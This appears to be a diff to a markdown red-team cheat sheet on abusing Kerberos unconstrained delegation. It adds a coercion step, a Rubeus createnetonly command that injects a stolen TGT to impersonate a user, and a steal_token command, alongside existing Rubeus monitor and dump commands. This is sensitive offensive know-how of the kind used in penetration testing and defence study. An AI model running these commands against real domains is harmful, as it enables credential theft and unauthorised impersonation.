@@ -36,6 +36,9 @@ Rubeus monitor /interval:<interval> /nowrap
 Rubeus monitor /interval:<interval> /targetuser:<user>
 ```
 
+# Force authentication
+
+* Use a coercion method to force authentication from a target to the host that supports unconstrained delegation. 
 
 # Extract TGT 
 
@@ -45,6 +48,18 @@ Rubeus monitor /interval:<interval> /targetuser:<user>
 Rubeus.exe dump /luid:<luid> /nowrap
 ```
 # Leverage the TGT
+
+* Use Rubeus to leverage the TGT
+
+```
+Rubeus.exe createnetonly /program:<program such as cmd.exe> /domain:<domain> /user:<user to impersonate> /password:<any fake password> /ticket:<TGT>
+```
+
+* Then impersonate the process
+
+```
+steal_token <PID> 
+```
 
 
 
